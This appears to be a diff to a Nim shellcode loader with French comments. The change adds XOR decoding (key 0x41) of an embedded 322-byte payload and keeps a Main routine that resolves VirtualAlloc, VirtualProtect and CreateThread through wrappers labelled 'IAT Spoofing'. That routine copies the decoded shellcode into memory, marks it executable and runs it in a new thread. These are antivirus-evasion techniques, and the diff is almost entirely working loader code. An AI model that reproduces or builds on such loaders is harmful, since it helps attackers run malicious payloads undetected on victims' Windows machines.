@@ -89,48 +89,27 @@ proc iat_CreateThread(kernel32:HMODULE,threadId:LPDWORD,mem_allocated:LPTHREAD_S
 
   return handle
 
-proc Main() =
-  # Chargement de la DLL
-  let kernel32 = LoadLibraryA("kernel32.dll")
-  let allocated = iat_VirtualAlloc(kernel32,shellcode.len)
 
 
-  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
-  var oldProtect: DWORD
-  # discard VirtualProtect(allocated, cast[SIZE_T](shellcode.len), PAGE_EXECUTE_READ, addr oldProtect)
+proc xor_tab(tab: array[322,byte]): array[322,byte] =
+    var copy: array[322,byte] = tab
+    for i in 0 ..< tab.len:
+        copy[i] = tab[i] xor 0x41
+    return copy
 
-
-  let iat_protect = iat_VirtualProtect(kernel32,allocated,shellcode.len,PAGE_EXECUTE_READ, addr old_protect)
-
-  if iat_protect == 0 :
-    quit(0)
-
-  var threadId: DWORD
-  let thread = iat_CreateThread(kernel32,addr threadId,cast[LPTHREAD_START_ROUTINE](allocated))
-  # let thread = CreateThread(
-  #   nil,                                    # lpThreadAttributes
-  #   0,                                      # dwStackSize
-  #   cast[LPTHREAD_START_ROUTINE](allocated), # lpStartAddress
-  #   nil,                                    # lpParameter
-  #   0,                                      # dwCreationFlags
-  #   addr threadId                           # lpThreadId
-  # )
-  if thread == 0:
-    echo "thread creation failed"
-  discard WaitForSingleObject(thread,INFINITE)
-  discard CloseHandle(thread)
-
-  
     
 proc Main() =
+  # Déchiffrement XOR
+  let shellcode_decrypted = xor_tab(shellcode)
+
   # IAT Spoofing
   let kernel32 = LoadLibraryA("kernel32.dll")
-  let allocated = iat_VirtualAlloc(kernel32, shellcode.len)
+  let allocated = iat_VirtualAlloc(kernel32, shellcode_decrypted.len)
 
-  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
+  copyMem(allocated, unsafeAddr shellcode_decrypted[0], shellcode_decrypted.len)
 
   var oldProtect: DWORD
-  let iat_protect = iat_VirtualProtect(kernel32, allocated, shellcode.len, PAGE_EXECUTE_READ, addr oldProtect)
+  let iat_protect = iat_VirtualProtect(kernel32, allocated, shellcode_decrypted.len, PAGE_EXECUTE_READ, addr oldProtect)
 
   if iat_protect == 0:
     echo "VirtualProtect failed"
